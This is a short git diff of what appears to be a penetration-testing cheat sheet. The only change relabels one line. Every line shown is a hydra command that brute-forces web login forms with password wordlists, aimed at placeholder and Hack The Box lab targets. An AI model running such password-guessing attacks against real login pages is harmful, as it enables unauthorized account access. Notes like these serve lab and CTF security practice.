@@ -12,7 +12,7 @@ Attack on htaccess protected web directory
 Need to use BurpSuite to capture post request parameters
 * `hydra -l admin -P /usr/share/wordlists/rockyou.txt victim-ip http-post-form "/backend/backend/auth/signin:_session_key=9QGD43r7Xdek5yh20YNcBLzVcHXxfaBKPNhnygC2&_token=R9TYkP5uOHhpGkojRqsHcdl2DIHqlCaficKdAjkm&postback=1&login=^USER^&password=^PASS^:F=Forgot"`
 
-* Tested for admin user: `hydra -l admin -P /usr/share/wordlists/rockyou.txt nineveh.htb http-post-form "/department/login.php:PHPSESSID=ephh03pnv3990cudqf5oev4g74&username=^USER^&password=^PASS^:F=Invalid"`
+* (Tested) admin user: `hydra -l admin -P /usr/share/wordlists/rockyou.txt nineveh.htb http-post-form "/department/login.php:PHPSESSID=ephh03pnv3990cudqf5oev4g74&username=^USER^&password=^PASS^:F=Invalid"`
 
 * PHP web: `hydra 10.10.10.43 -l user -P /usr/share/SecLists/Passwords/phpbb.txt https-post-form "/db/index.php:password=^PASS^&proc_login=true:Incorrect password"`
 
